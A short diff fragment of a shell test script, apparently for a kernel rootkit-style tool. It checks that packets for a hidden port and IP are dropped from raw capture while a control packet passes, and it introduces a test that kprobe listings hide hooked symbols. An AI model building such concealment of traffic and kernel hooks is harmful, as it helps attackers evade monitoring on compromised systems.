+                ok "tpacket raw: hidden port/IP packets dropped, control packet received"
+            else
+                bad "tpacket raw: drop filter failed (ctl=$_tp_ctl port=$_tp_port ip=$_tp_ip)"
+            fi;;
+    esac
+else
+    bad "tpacket raw: python3 unavailable"
+fi
 
 echo "=== C31: kprobes list/events hide our hooked symbols ==="
 # On the kprobe tier every hook is a live kprobe; debugfs/tracefs
